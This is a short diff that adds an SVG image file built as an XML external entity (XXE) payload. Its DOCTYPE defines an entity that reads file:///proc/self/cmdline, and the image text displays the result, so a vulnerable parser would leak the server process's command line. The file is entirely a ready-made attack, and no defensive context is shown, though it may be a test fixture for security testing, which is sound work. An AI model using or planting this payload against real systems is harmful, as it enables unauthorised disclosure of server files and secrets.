@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///proc/self/cmdline">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="500" height="120">
+<rect width="500" height="120" fill="#fff"/>
+<text x="10" y="50" font-size="16">PROC:&xxe;</text>
+</svg>
